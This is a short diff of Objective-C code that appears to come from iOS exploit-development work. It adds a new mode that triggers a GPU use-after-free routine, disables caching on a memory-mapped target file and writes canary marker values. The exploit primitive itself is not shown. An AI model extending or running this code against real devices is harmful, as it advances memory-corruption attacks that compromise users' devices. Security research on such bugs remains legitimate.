@@ -77,7 +77,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     gpu_canary_store(c, 6, 1); /* helper_ready */
 
     uint32_t mode = gpu_canary_load(c, 9);
-    if (mode == 0 || mode == 1 || mode == 3) {
+    if (mode == 0 || mode == 1 || mode == 3 || mode == 4) {
         [self submitUAFWithGate:c dir:dir mode:mode];
     }
 
@@ -141,6 +141,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
         NSString *tp = [[dir URLByAppendingPathComponent:@"gpu_canary_target.bin"] path];
         int tfd = open(tp.UTF8String, O_RDWR);
         if (tfd < 0) { gpu_canary_store(c, 7, 0xE3); [self fail:0xE3]; }
+        fcntl(tfd, F_NOCACHE, 1);
         target = mmap(NULL, GPU_CANARY_BYTES, PROT_READ | PROT_WRITE, MAP_SHARED, tfd, 0);
         close(tfd);
         if (mode == 3) {
@@ -152,6 +153,9 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     } else {
         target = mmap(NULL, GPU_CANARY_BYTES, PROT_READ | PROT_WRITE,
                       MAP_PRIVATE | MAP_ANON, -1, 0);
+        if (mode == 4) {
+            gpu_canary_store(c, 2, 0xC0FFEE11u);
+        }
     }
     if (target == MAP_FAILED) { gpu_canary_store(c, 7, 0xE4); [self fail:0xE4]; }
 
